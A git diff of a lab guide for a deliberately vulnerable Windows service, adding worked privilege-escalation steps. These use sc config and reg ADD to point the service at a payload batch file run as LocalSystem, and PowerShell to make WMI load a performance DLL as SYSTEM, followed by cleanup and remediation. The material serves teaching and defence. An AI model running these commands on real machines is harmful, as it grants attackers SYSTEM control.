@@ -51,10 +51,10 @@ The Damn Vulnerable Windows Service service was stopped successfully.
 
 Modify the configuration
 ```console
-c:\Temp>sc config DVWS binpath= "C:\Windows\system32\cmd.exe /C C:\Temp\payload.bat"
+C:\Temp>sc config DVWS binpath= "C:\Windows\system32\cmd.exe /C C:\Temp\payload.bat"
 [SC] ChangeServiceConfig SUCCESS
 
-c:\Temp>sc config DVWS obj= "LocalSystem"
+C:\Temp>sc config DVWS obj= "LocalSystem"
 [SC] ChangeServiceConfig SUCCESS
 ```
 
@@ -80,10 +80,10 @@ More help is available by typing NET HELPMSG 2186.
 
 Cleanup
 ```console
-c:\Temp>sc config DVWS binpath= "C:\DVWS\Vuln Service\service.exe"
+C:\Temp>sc config DVWS binpath= "C:\DVWS\Vuln Service\service.exe"
 [SC] ChangeServiceConfig SUCCESS
 
-c:\Temp>sc config DVWS obj= "NT AUTHORITY\LocalService" password= ""
+C:\Temp>sc config DVWS obj= "NT AUTHORITY\LocalService" password= ""
 [SC] ChangeServiceConfig SUCCESS
 
 C:\Temp>net start DVWS
@@ -109,7 +109,7 @@ The Damn Vulnerable Windows Service service was started successfully.
 
 ### Description
 
-On Windows, the configuration of each installed service is saved in the registry under the key `HKLM\SYSTEM\CurrentControlSet\Services`. For example, if the name of a given service is `SomeService`, a registry key with the same name is created: `HKLM\SYSTEM\CurrentControlSet\Services\SomeService`, and is populated with some mandatory sub-keys and values. Since registry keys are securable objects, fine-grained access rights can be configured (in a similar way to file system folders for example). This means that low privilege users could be granted special permissions that are not present by default. Such permissions would allow low privilege users to alter the configuration of an existing service and therefore escalate their privileges.
+In Windows, the configuration of each installed service is saved in the registry under the key `HKLM\SYSTEM\CurrentControlSet\Services`. For example, if the name of a given service is `SomeService`, a registry key with the same name is created: `HKLM\SYSTEM\CurrentControlSet\Services\SomeService`, and is populated with some mandatory sub-keys and values. Since registry keys are securable objects, fine-grained access rights can be configured (in a similar way to file system folders for example). This means that low privilege users could be granted special permissions that are not present by default. Such permissions would allow low privilege users to alter the configuration of an existing service and therefore escalate their privileges.
 
 ### Script Output
 
@@ -150,20 +150,80 @@ __Scenario #1__ - The current user has `WriteData/AddFile` rights
 4. __Start the service__
 5. __Cleanup__
 
+Stop the service
+```console
+C:\Temp>net stop DVWS
+The Damn Vulnerable Windows Service service is stopping..
+The Damn Vulnerable Windows Service service was stopped successfully.
+```
+
+Modify the configuration
+```console
+C:\Temp>reg ADD HKLM\SYSTEM\CurrentControlSet\Services\DVWS /v ImagePath /d "C:\Windows\System32\cmd.exe /C C:\Temp\payload.bat" /f
+The operation completed successfully.
+
+C:\Temp>reg ADD HKLM\SYSTEM\CurrentControlSet\Services\DVWS /v ObjectName /d "LocalSystem" /f
+The operation completed successfully.
+```
+
+Start the service
+```console
+C:\Temp>net start DVWS
+The service is not responding to the control function.
+
+More help is available by typing NET HELPMSG 2186.
+```
+
+ℹ️ If you get the error code `2186`, this is perfectly fine. It means `The service is not responding to the control function`. Service binaries are supposed to implement special functions that the SCM uses to control it (e.g.: start/stop). Here we replaced the target binary with `cmd.exe`, which does not implement these control functions, hence the error.
+
+Cleanup
+```console
+C:\Temp>reg ADD HKLM\SYSTEM\CurrentControlSet\Services\DVWS /v ImagePath /d "C:\DVWS\Vuln Service\service.exe" /f
+The operation completed successfully.
+
+C:\Temp>reg ADD HKLM\SYSTEM\CurrentControlSet\Services\DVWS /v ObjectName /d "NT AUTHORITY\LocalService" /f
+The operation completed successfully.
+
+C:\Temp>net start DVWS
+The Damn Vulnerable Windows Service service is starting.
+The Damn Vulnerable Windows Service service was started successfully.
+```
+
 __Scenario #2__ - The current user has `AppendData/AddSubdirectory` rights
 
 1. __Create a Windows Performance DLL__ and copy it to the machine
 2. __Create a Performance sub-key__ and populate it with the appropriate values
-3. __Trigger the actualization of the Windows Performance Counters__ to force the WMI to load the DLL as SYSTEM
+3. __Trigger the actualization of the Windows Performance Counters__ to force the WMI service to load the DLL as SYSTEM
 4. __Cleanup__
 
-ℹ️ Note that, in this second scenario, the vulnerable service does not need to be restarted.
+Create a `Performance` sub-key and populate it
+```powershell
+$ServiceKey = "SYSTEM\CurrentControlSet\Services\DVWS\Performance"
+[Microsoft.Win32.Registry]::LocalMachine.CreateSubKey($ServiceKey)
+New-ItemProperty -Path "HKLM:$($ServiceKey)" -Name Library -Value "C:\Temp\winperf.dll" -PropertyType String -Force | Out-Null
+New-ItemProperty -Path "HKLM:$($ServiceKey)" -Name Open -Value "OpenPerfData" -PropertyType String -Force | Out-Null
+New-ItemProperty -Path "HKLM:$($ServiceKey)" -Name Collect -Value "CollectPerfData" -PropertyType String -Force | Out-Null
+New-ItemProperty -Path "HKLM:$($ServiceKey)" -Name Close -Value "ClosePerfData" -PropertyType String -Force | Out-Null
+```
 
-:construction: TODO :construction:
+⚠️ The names that are set in the `Open`, `Collect` and `Close` values must match the name of the functions that are exported in the DLL.
+
+Trigger the actualization of the Windows Performance Counters
+```powershell
+Get-WmiObject -List | Where-Object { $_.Name -Like "Win32_Perf*" }
+```
+
+Cleanup
+```powershell
+[Microsoft.Win32.Registry]::LocalMachine.DeleteSubKey($ServiceKey)
+```
 
 ### Remediation
 
-:construction: TODO :construction:
+1. Open the registry editor as an administrator
+2. Go to the vulnerable service node under `HKLM\SYSTEM\CurrentControlSet\Services`
+3. Right-click and select "Permissions..." in the menu
+4. Review the ACL and remove any unnecessary permission that would have been granted to low privilege users
 
 ## Binary Permissions
 
